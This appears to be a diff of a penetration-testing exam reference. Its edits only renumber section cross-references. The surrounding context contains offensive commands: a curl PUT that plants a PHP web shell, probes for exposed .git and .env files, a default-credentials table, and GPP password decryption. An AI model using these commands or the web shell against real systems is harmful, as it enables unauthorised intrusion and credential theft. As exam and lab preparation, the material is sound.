@@ -96,7 +96,7 @@ ip -4 -o addr show dev tun0  # run again after connecting the exam VPN
 <pre class="ref-code"><code class="language-bash"># Core commands — verify BEFORE exam day:
 command -v nmap autorecon gobuster feroxbuster ffuf nikto whatweb wpscan
 command -v hydra hashcat john nxc netexec impacket-psexec evil-winrm
-command -v bloodhound-ce-python rusthound-ce bloodhound-start sharphound responder   # responder: verify installed only — poisoning/spoofing prohibited; passive -A only (see 03 §8.2)
+command -v bloodhound-ce-python rusthound-ce bloodhound-start sharphound responder   # responder: verify installed only — poisoning/spoofing prohibited; passive -A only (see §13.2)
 command -v chisel socat msfconsole searchsploit smbclient ldapsearch snmpwalk
 command -v certipy burpsuite
 command -v git git-dumper
@@ -210,7 +210,7 @@ echo "Open TCP: $ports"
 # If lists differ materially: inspect --reason, packet loss, VPN/pivot path and one known service.
 
 # STEP 2: TARGETED VERSION + DEFAULT-SCRIPT FINGERPRINT (-sC -sV) — confirmed opens only
-# Standard detail pass for this app (same as 09 §19.2): -sC = default NSE scripts, -sV = version detection.
+# Standard detail pass for this app (same as §19.2): -sC = default NSE scripts, -sV = version detection.
 test -z "$ports" &amp;&amp; echo "NO OPEN PORTS EXTRACTED — re-check scans/nmap/tcp-all.nmap; do NOT run STEP 2 until $ports is non-empty"   # never "exit 1" here: pasted into an interactive pane it kills your shell
 test -n "$ports" &amp;&amp; sudo nmap -Pn -n -sC -sV -p "$ports" -oA scans/nmap/tcp-detail "$IP"
 
@@ -620,8 +620,8 @@ ffuf -u "$WEB_URL/FUZZ" \
 # Essential paths to always check:
 curl -s "$WEB_URL/robots.txt"
 curl -s "$WEB_URL/sitemap.xml"
-curl -s "$WEB_URL/.git/HEAD"            # Exposed git repo! — see 03 §6.1A before downloading source
-curl -s "$WEB_URL/.git/config"   # same rule — 03 §6.1A
+curl -s "$WEB_URL/.git/HEAD"            # Exposed git repo! — see §6.1A before downloading source
+curl -s "$WEB_URL/.git/config"   # same rule — §6.1A
 # Rule note: do not reconstruct/download exposed source locally unless it is necessary
 # to compromise this target; delete the local copy after the objective.
 curl -s "$WEB_URL/.env"                 # Environment vars
@@ -726,7 +726,7 @@ curl -X PUT "$WEB_URL/shell.php" -d "&lt;?php system(\$_GET['cmd']); ?&gt;"
 
 # ── DEFAULT CREDENTIALS TABLE ──
 # Always check these on every web app:
-# Tomcat:        admin:admin | tomcat:tomcat | admin:tomcat | tomcat:s3cr3t | admin:s3cr3t | admin:password | tomcat:password | admin:manager   # canonical list — same in 03 §6.10
+# Tomcat:        admin:admin | tomcat:tomcat | admin:tomcat | tomcat:s3cr3t | admin:s3cr3t | admin:password | tomcat:password | admin:manager   # canonical list — same in §6.10
 # Jenkins:       admin:admin | admin:(blank)
 # phpMyAdmin:    root:(blank) | root:root | root:toor
 # Nagios:        nagiosadmin:nagios
@@ -833,7 +833,7 @@ smbclient //$IP/SHARE -U user --pw-nt-hash NTLMHASH
 #   - Sysvol/NETLOGON → Group Policy → GPP passwords (cpassword)
 # GPP password decrypt:
 gpp-decrypt "ENCRYPTEDPASSWORD"
-# Or: smbclient "//$DC/SYSVOL" -U "$DOMAIN/$AUTH_USER" -c 'recurse; ls Policies/*/MACHINE/Preferences/Groups/Groups.xml'   # or nxc … -M gpp_password (see 09 §18.3)
+# Or: smbclient "//$DC/SYSVOL" -U "$DOMAIN/$AUTH_USER" -c 'recurse; ls Policies/*/MACHINE/Preferences/Groups/Groups.xml'   # or nxc … -M gpp_password (see §18.3)
 </code></pre>
 </details>
 <details id="ref-4-7-ldap-ports-389-636-3268-3269">
@@ -1561,7 +1561,7 @@ SOURCE + PREREQUISITE REVIEW
       ↓
 TARGET
 </code></pre>
-<p>Canonical LOCAL/REMOTE gate: the <strong>CVE Context Card in 03 §5.4</strong> is the one canonical card — fill it before giving a version-based exploit serious time. This section is the triage workflow; the card is the per-CVE record.</p>
+<p>Canonical LOCAL/REMOTE gate: the <strong>CVE Context Card in §5.4</strong> is the one canonical card — fill it before giving a version-based exploit serious time. This section is the triage workflow; the card is the per-CVE record.</p>
 <p>For every candidate CVE record:</p>
 <ul>
 <li>[ ] CVE ID</li>
